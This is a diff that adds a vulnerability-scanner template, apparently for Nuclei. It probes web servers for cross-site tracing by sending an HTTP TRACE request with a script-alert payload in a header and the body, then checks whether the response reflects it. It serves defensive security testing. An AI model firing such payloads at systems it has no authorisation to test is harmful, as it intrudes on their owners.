@@ -1,0 +1,40 @@
+id: cross-site-tracing-xss
+info:
+  name: Cross Site Tracing - Cross-Site Scripting
+  severity: low
+  tags:
+  - xss
+  - trace
+  - generic
+  - vuln
+requests:
+- raw:
+  - 'TRACE / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Header: <script>alert(document.domain)</script>
+
+    Content-Length: 27
+
+
+    <script>alert(document.domain)</script>
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: and
+    words:
+    - 'Header: <script>alert(document.domain)</script>'
+    - TRACE
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+    - message/http
+  - type: status
+    status:
+    - 200
